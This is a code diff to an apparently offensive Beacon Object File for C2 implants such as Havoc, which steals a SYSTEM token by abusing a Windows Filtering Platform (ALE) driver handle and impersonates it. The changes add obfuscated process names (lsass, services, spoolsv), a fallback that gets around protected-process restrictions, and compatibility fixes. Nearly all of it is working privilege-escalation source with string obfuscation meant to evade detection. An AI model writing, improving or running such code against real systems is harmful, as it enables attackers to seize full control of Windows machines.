@@ -206,6 +206,12 @@ typedef struct { ULONG_PTR TokenHandle; } IOCTL_QRY_OUT;
 __attribute__((section(".data"))) static char *g_ob = (char*)(ULONG_PTR)1;
 __attribute__((section(".data"))) static int    g_op = 0;
 __attribute__((section(".data"))) static int    g_os = 0;
+/* cli4bofs EAX zeroing -- volatile prevents dead-store elimination.
+ * ZERO_G_INIT forces the store through a register so EAX is zeroed;
+ * a plain g_init=0 compiles to movl $0,addr(%rip) which is
+ * immediate-to-memory and leaves EAX untouched. */
+__attribute__((section(".data"))) static volatile int g_init = 1;
+#define ZERO_G_INIT() do { int _z = 0; g_init = _z; (void)_z; } while(0)
 
 /* ================================================================
  * Output buffer — single BeaconOutput call
@@ -294,6 +300,14 @@ static const unsigned char g_enc_svc[] = {
     0x19,0x37, 0x52,0x37, 0x4F,0x37, 0x52,0x37
 };
 #define ENC_SVC_BYTES 24
+
+/* L"spoolsv.exe" — s=44 p=47 o=58 o=58 l=5B s=44 v=41 .=19 e=52 x=4F e=52 */
+static const unsigned char g_enc_spoolsv[] = {
+    0x44,0x37, 0x47,0x37, 0x58,0x37, 0x58,0x37,
+    0x5B,0x37, 0x44,0x37, 0x41,0x37, 0x19,0x37,
+    0x52,0x37, 0x4F,0x37, 0x52,0x37
+};
+#define ENC_SPOOLSV_BYTES 22
 
 /* ================================================================ */
 
@@ -514,7 +528,7 @@ static LONG ioc_qry(HANDLE ale, LUID *luid, HANDLE *out_token) {
 void go(char *args, int alen)
 {
     DWORD target_pid = 0;
-    if (alen > 0) {
+    if (args && alen > 0) {
         datap parser;
         BeaconDataParse(&parser, args, alen);
         target_pid = (DWORD)BeaconDataInt(&parser);
@@ -531,31 +545,11 @@ void go(char *args, int alen)
     MSVCRT$memset(bfe_name, 0, sizeof(bfe_name));
     if (bfe_pid == 0) {
         out_printf("[!] E01\n");
-        out_flush(); return;
+        out_flush(); ZERO_G_INIT(); return;
     }
     out_printf("[*] S1:%lu\n", bfe_pid);
 
-    /* Phase 2: Find SYSTEM target process */
-    if (target_pid == 0) {
-        wchar_t pname[32];
-        MSVCRT$memset(pname, 0, sizeof(pname));
-        xdecw(pname, g_enc_lsa, ENC_LSA_BYTES);
-        target_pid = find_proc_pid(pname);
-        MSVCRT$memset(pname, 0, sizeof(pname));
-        if (target_pid == 0) {
-            MSVCRT$memset(pname, 0, sizeof(pname));
-            xdecw(pname, g_enc_svc, ENC_SVC_BYTES);
-            target_pid = find_proc_pid(pname);
-            MSVCRT$memset(pname, 0, sizeof(pname));
-        }
-    }
-    if (target_pid == 0) {
-        out_printf("[!] E02\n");
-        out_flush(); return;
-    }
-    out_printf("[*] S2:%lu\n", target_pid);
-
-    /* Phase 3: Enable SeDebugPrivilege, then open process handles
+    /* Phase 2: Enable SeDebugPrivilege (before target selection)
      *
      * Admin tokens have SeDebugPrivilege but it is Disabled by default.
      * NtOpenProcess on SYSTEM processes requires it to be Enabled.
@@ -583,13 +577,41 @@ void go(char *args, int alen)
     HANDLE bfe_proc = open_proc(bfe_pid, MY_PROCESS_DUP_HANDLE | MY_PROCESS_QUERY_INFO);
     if (!bfe_proc) {
         out_printf("[!] E03\n");
-        out_flush(); return;
+        out_flush(); ZERO_G_INIT(); return;
     }
-    HANDLE sys_proc = open_proc(target_pid, MY_PROCESS_DUP_HANDLE | MY_PROCESS_QUERY_INFO);
-    if (!sys_proc) {
-        out_printf("[!] E04\n");
-        NTDLL$NtClose(bfe_proc); out_flush(); return;
+
+    /* Phase 3: Find and open SYSTEM target process (with PPL fallback)
+     *
+     * lsass.exe is PPL-protected on modern builds. If open_proc fails
+     * on the first candidate, fall through to services.exe, then
+     * spoolsv.exe. All run as SYSTEM and hold token handles. */
+    HANDLE sys_proc = NULL;
+    if (target_pid != 0) {
+        sys_proc = open_proc(target_pid, MY_PROCESS_DUP_HANDLE | MY_PROCESS_QUERY_INFO);
+        if (!sys_proc) {
+            out_printf("[!] E04\n");
+            NTDLL$NtClose(bfe_proc); out_flush(); ZERO_G_INIT(); return;
+        }
+    } else {
+        const unsigned char *cand_enc[] = { g_enc_lsa, g_enc_svc, g_enc_spoolsv };
+        const int cand_len[] = { ENC_LSA_BYTES, ENC_SVC_BYTES, ENC_SPOOLSV_BYTES };
+        wchar_t pname[32];
+        int ci;
+        for (ci = 0; ci < 3; ci++) {
+            MSVCRT$memset(pname, 0, sizeof(pname));
+            xdecw(pname, cand_enc[ci], cand_len[ci]);
+            DWORD pid = find_proc_pid(pname);
+            MSVCRT$memset(pname, 0, sizeof(pname));
+            if (pid == 0) continue;
+            HANDLE h = open_proc(pid, MY_PROCESS_DUP_HANDLE | MY_PROCESS_QUERY_INFO);
+            if (h) { target_pid = pid; sys_proc = h; break; }
+        }
+        if (!sys_proc) {
+            out_printf("[!] E02\n");
+            NTDLL$NtClose(bfe_proc); out_flush(); ZERO_G_INIT(); return;
+        }
     }
+    out_printf("[*] S2:%lu\n", target_pid);
 
     /* Phase 4: Enumerate handles */
     out_printf("[*] S4\n");
@@ -602,16 +624,16 @@ void go(char *args, int alen)
 
     if (st != STATUS_SUCCESS) {
         out_printf("[!] E05:0x%08lx\n", (ULONG)st);
-        NTDLL$NtClose(sys_proc); out_flush(); return;
+        NTDLL$NtClose(sys_proc); out_flush(); ZERO_G_INIT(); return;
     }
     if (!ale_handle) {
         out_printf("[!] E06\n");
-        NTDLL$NtClose(sys_proc); out_flush(); return;
+        NTDLL$NtClose(sys_proc); out_flush(); ZERO_G_INIT(); return;
     }
     out_printf("[+] S5\n");
     if (tok_val == 0) {
         out_printf("[!] E07:%lu\n", target_pid);
-        NTDLL$NtClose(ale_handle); NTDLL$NtClose(sys_proc); out_flush(); return;
+        NTDLL$NtClose(ale_handle); NTDLL$NtClose(sys_proc); out_flush(); ZERO_G_INIT(); return;
     }
     out_printf("[+] S6:0x%llx/%u\n",
                (unsigned long long)tok_val, (unsigned)tok_type);
@@ -623,7 +645,7 @@ void go(char *args, int alen)
     st = ioc_ref(ale_handle, target_pid, tok_val, &token_luid);
     if (st != STATUS_SUCCESS) {
         out_printf("[!] E08:0x%08lx\n", (ULONG)st);
-        NTDLL$NtClose(ale_handle); out_flush(); return;
+        NTDLL$NtClose(ale_handle); out_flush(); ZERO_G_INIT(); return;
     }
     out_printf("[+] S7:%08lx:%08lx\n",
                token_luid.HighPart, token_luid.LowPart);
@@ -634,7 +656,7 @@ void go(char *args, int alen)
     NTDLL$NtClose(ale_handle); ale_handle = NULL;
     if (st != STATUS_SUCCESS || !raw_token) {
         out_printf("[!] E09:0x%08lx\n", (ULONG)st);
-        out_flush(); return;
+        out_flush(); ZERO_G_INIT(); return;
     }
     out_printf("[+] S8\n");
 
@@ -670,7 +692,7 @@ void go(char *args, int alen)
 
     if (st != STATUS_SUCCESS || !imp_token) {
         out_printf("[!] E10:0x%08lx\n", (ULONG)st);
-        out_flush(); return;
+        out_flush(); ZERO_G_INIT(); return;
     }
     out_printf("[+] S9\n");
 
@@ -681,18 +703,17 @@ void go(char *args, int alen)
 
     if (st != STATUS_SUCCESS) {
         out_printf("[!] E11:0x%08lx\n", (ULONG)st);
-        BeaconUseToken(imp_token);
         out_printf("[+] S9f\n");
     } else {
-        BeaconUseToken(imp_token);
         out_printf("[+] OK\n");
     }
 
-    /* FIX #4: Do NOT close imp_token after BeaconUseToken.
-     * Havoc may store the raw handle for token-revert.
-     * Closing it risks a dangling handle. Will be cleaned
-     * up on token-revert or Demon exit. */
+    /* Do NOT close imp_token after impersonation.
+     * The token handle must remain valid for the duration of
+     * the impersonation. Closing it here would leave a dangling
+     * thread token. Cleaned up on thread exit / token revert. */
 
     out_printf("\n[*] Done.\n");
     out_flush();
+    ZERO_G_INIT();
 }
